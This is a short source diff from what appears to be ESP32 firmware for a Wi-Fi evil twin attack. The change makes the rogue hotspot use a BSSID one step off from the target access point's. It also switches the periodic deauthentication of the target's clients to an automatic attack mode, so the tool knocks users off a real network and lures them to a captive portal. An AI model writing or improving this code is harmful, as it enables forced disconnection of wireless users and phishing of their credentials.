@@ -237,7 +237,16 @@ esp_err_t evil_twin_start_attack_with_template_bssid_channel(const char *ssid,
     xSemaphoreGive(s_storage_mutex);
   }
 
-  esp_err_t wifi_err = wifi_service_change_to_hotspot_with_bssid_and_channel(ssid, bssid, channel);
+  uint8_t portal_bssid[SPI_WIFI_EVIL_TWIN_BSSID_LEN];
+  const uint8_t *hotspot_bssid = NULL;
+  if (bssid != NULL) {
+    const size_t last_index = sizeof(portal_bssid) - 1;
+    memcpy(portal_bssid, bssid, sizeof(portal_bssid));
+    portal_bssid[last_index] = bssid[last_index] == 0 ? 1 : bssid[last_index] - 1;
+    hotspot_bssid = portal_bssid;
+  }
+  esp_err_t wifi_err =
+      wifi_service_change_to_hotspot_with_bssid_and_channel(ssid, hotspot_bssid, channel);
   if (wifi_err != ESP_OK) {
     ESP_LOGE(TAG, "Failed to start Evil Twin hotspot: %s", esp_err_to_name(wifi_err));
     return wifi_err;
@@ -254,7 +263,7 @@ esp_err_t evil_twin_start_attack_with_template_bssid_channel(const char *ssid,
     wifi_ap_record_t target = {0};
     memcpy(target.bssid, bssid, SPI_WIFI_EVIL_TWIN_BSSID_LEN);
     target.primary = channel;
-    if (!wifi_deauther_start(&target, WIFI_DEAUTHER_TYPE_INVALID_AUTH, true)) {
+    if (!wifi_deauther_start(&target, WIFI_DEAUTHER_TYPE_AUTO, true)) {
       ESP_LOGE(TAG, "Failed to start periodic Evil Twin deauth");
       captive_portal_service_stop();
       wifi_service_stop_hotspot();
